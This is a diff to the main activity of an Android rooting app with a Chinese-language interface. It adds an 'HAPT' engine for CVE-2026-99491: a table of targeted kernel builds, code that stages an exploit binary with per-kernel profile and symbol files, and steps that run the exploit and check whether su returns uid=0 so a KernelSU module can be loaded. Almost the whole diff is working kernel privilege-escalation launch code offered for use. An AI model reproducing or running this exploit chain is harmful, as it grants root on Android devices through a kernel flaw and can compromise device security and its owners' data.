@@ -325,6 +325,20 @@ public class MainActivity extends Activity {
             {"6.6.139-android15-8-g51a21ba1eeac-abogki583315530-4k", "BRS-125"}
     };
 
+    // CVE-2026-99491 HAPT per-kernel key=value profiles + 226-symbol ko-syms
+    // (static profiles from hapt-99491 v2.1.2; adds 6.18.21 / 6.12.38 /
+    // 6.12.23 / 6.6.89 / 6.1.157 builds that had no built-in 99491 payload).
+    private static final String[][] HAPT_KERNELS = {
+            {"6.18.21-android17-5-gfee2325de189-abogki572422516-4k", "gfee2325de189"},
+            {"6.18.21-android17-5-g928d1bb4f1d7-abogki542339678-4k", "g928d1bb4f1d7"},
+            {"6.12.38-android16-5-g4b3671e1f5b7-abogki460618149-4k", "g4b3671e1f5b7"},
+            {"6.12.38-android16-5-gfde7767f6ef6-abogki481467632-4k", "gfde7767f6ef6"},
+            {"6.12.23-android16-5-gcd85666d7884-abogki452537391-4k", "gcd85666d7884"},
+            {"6.6.89-android15-8-g082e5a98dac1-abogki463734347-4k", "g082e5a98dac1"},
+            {"6.1.157-android14-11-g19a495a97bff", "g19a495a97bff"},
+            {"6.1.157-android14-11-g2646292297b1", "g2646292297b1"}
+    };
+
     // name, package, engine flavor, official download page
     private static final String[][] MANAGER_CANDIDATES = {
             {"KernelSU", "me.weishu.kernelsu", "kernelsu",
@@ -5303,6 +5317,14 @@ public class MainActivity extends Activity {
         return null;
     }
 
+    private static String haptTokenForKernel(String kernel) {
+        if (kernel == null) return null;
+        for (String[] h : HAPT_KERNELS) {
+            if (h[0].equals(kernel)) return h[1];
+        }
+        return null;
+    }
+
     private static boolean supportsKernel(String chain, String kernel) {
         if (CHAIN_143204.equals(chain)) {
             for (String k : KERNELS_143204) {
@@ -5317,7 +5339,8 @@ public class MainActivity extends Activity {
             return false;
         }
         if (CHAIN_99491.equals(chain)) {
-            if (REL.equals(kernel) || honeyLabelForKernel(kernel) != null) return true;
+            if (REL.equals(kernel) || honeyLabelForKernel(kernel) != null
+                    || haptTokenForKernel(kernel) != null) return true;
             return generatedAdaptKernel.equals(kernel)
                     && !generatedAdaptDir.isEmpty();
         }
@@ -9884,6 +9907,97 @@ public class MainActivity extends Activity {
                         String suHoney = Shell.exec("su -c id 2>&1");
                         append("[*] su 检测: " + firstLine(suHoney) + "\n");
                         ok = suHoney.contains("uid=0");
+                        return;
+                    }
+
+                    // CVE-2026-99491 HAPT engine (built-in per-kernel
+                    // profile + 226-symbol ko-syms table).
+                    final String haptTok = haptTokenForKernel(currentKernel());
+                    if (CHAIN_99491.equals(selectedChain) && haptTok != null) {
+                        append("[*] 使用 CVE-2026-99491 内置载荷（HAPT " + haptTok + "）\n");
+                        setStatus("状态：正在准备 99491 内置载荷…", "#D8B36C");
+                        String srcHapt = Assets.extractHapt99491(MainActivity.this, haptTok);
+                        String baseSrc = Assets.extractAll(MainActivity.this);
+                        String prep = "rm -rf " + WORK + "/cache"
+                                + " && rm -f " + WORK + "/exp " + WORK + "/ksud "
+                                + WORK + "/kernelsu.ko " + WORK + "/extract_manager.sh "
+                                + WORK + "/profile.hapt " + WORK + "/syms.hapt "
+                                + WORK + "/ksu-patched.ko " + WORK + "/ksu-patched2.ko"
+                                + " && mkdir -p " + WORK
+                                + " && cp '" + srcHapt + "/exp99491' " + WORK + "/exp"
+                                + " && cp '" + srcHapt + "/profile' " + WORK + "/profile.hapt"
+                                + " && cp '" + srcHapt + "/syms' " + WORK + "/syms.hapt"
+                                + " && cp '" + baseSrc + "/ksud' '" + baseSrc
+                                + "/kernelsu.ko' '" + baseSrc + "/extract_manager.sh' " + WORK + "/"
+                                + " && chmod 755 " + WORK + "/exp " + WORK + "/ksud"
+                                + " && chmod 644 " + WORK + "/profile.hapt " + WORK
+                                + "/syms.hapt " + WORK + "/kernelsu.ko"
+                                + " && echo __HAPT_DEPLOY_OK__";
+                        String prepOut = Shell.exec(prep, 60000L);
+                        if (!prepOut.contains("__HAPT_DEPLOY_OK__")) {
+                            append(prepOut);
+                            setStatus("状态：99491 内置载荷部署失败", "#D88F8F");
+                            handled = true;
+                            return;
+                        }
+                        String bootNow = firstLine(Shell.exec(
+                                "cat /proc/sys/kernel/random/boot_id 2>/dev/null"));
+                        if (!bootNow.isEmpty()) {
+                            String mark = Shell.exec("mkdir -p " + WORK
+                                    + " && printf '%s\\n' '" + bootNow + "' > "
+                                    + WORK + "/exp.bootid 2>&1");
+                            if (mark.contains("Permission denied") || mark.contains("__ERR__")) {
+                                append(mark);
+                                setStatus("状态：写入本次开机标记失败", "#D88F8F");
+                                handled = true;
+                                return;
+                            }
+                        }
+                        String managerKsud, managerKo;
+                        if (KERNELSU_PKG.equals(chosen.pkg)) {
+                            managerKsud = WORK + "/ksud";
+                            managerKo = WORK + "/kernelsu.ko";
+                            append("[*] 管理器: " + chosen.name + " " + chosen.version
+                                    + "（内置官方载荷）\n");
+                        } else {
+                            append("[*] 管理器: " + chosen.name + " " + chosen.version
+                                    + "，从安装包提取载荷…\n");
+                            String ex = Shell.exec("sh " + WORK + "/extract_manager.sh "
+                                    + chosen.pkg + " " + WORK + " 2>&1");
+                            append(ex);
+                            if (!ex.contains("MGR_OK")) {
+                                setStatus("状态：管理器载荷提取失败", "#D88F8F");
+                                ui.post(new Runnable() {
+                                    public void run() {
+                                        showDialog("管理器载荷提取失败",
+                                                "无法从 " + chosen.name + " 的安装包提取匹配的 ksud/LKM。\n\n"
+                                                + "请确认该管理器仍然安装，且版本未变更；也可以改用 KernelSU。");
+                                    }
+                                });
+                                handled = true;
+                                return;
+                            }
+                            managerKsud = WORK + "/cache/ksud";
+                            managerKo = WORK + "/cache/kernelsu.ko";
+                        }
+                        Shell.exec("rm -f /data/local/tmp/ksu-a13.ko /data/local/tmp/ksu-patched.ko"
+                                + " && cp '" + managerKo + "' /data/local/tmp/ksu-a13.ko"
+                                + " && chmod 644 /data/local/tmp/ksu-a13.ko");
+                        append("[*] 执行提权…（HAPT 99491 内置载荷，可能需要 1–3 分钟）\n");
+                        setStatus("状态：正在提权，正在执行 99491 内置载荷…", "#D8B36C");
+                        ui.post(new Runnable() {
+                            public void run() { showExecDialog(); }
+                        });
+                        attempted = true;
+                        String cmd = "cd " + WORK + " && CVE99491_KSUD=" + managerKsud
+                                + " CVE99491_PROFILE=" + WORK + "/profile.hapt"
+                                + " ./exp --profile ./profile.hapt --syms ./syms.hapt 2>&1";
+                        String out = execWithProgress(cmd);
+                        append(out);
+                        setExecStage(4);
+                        String su = Shell.exec("su -c id 2>&1");
+                        append("[*] su 检测: " + firstLine(su) + "\n");
+                        ok = su.contains("uid=0");
                         return;
                     }
 
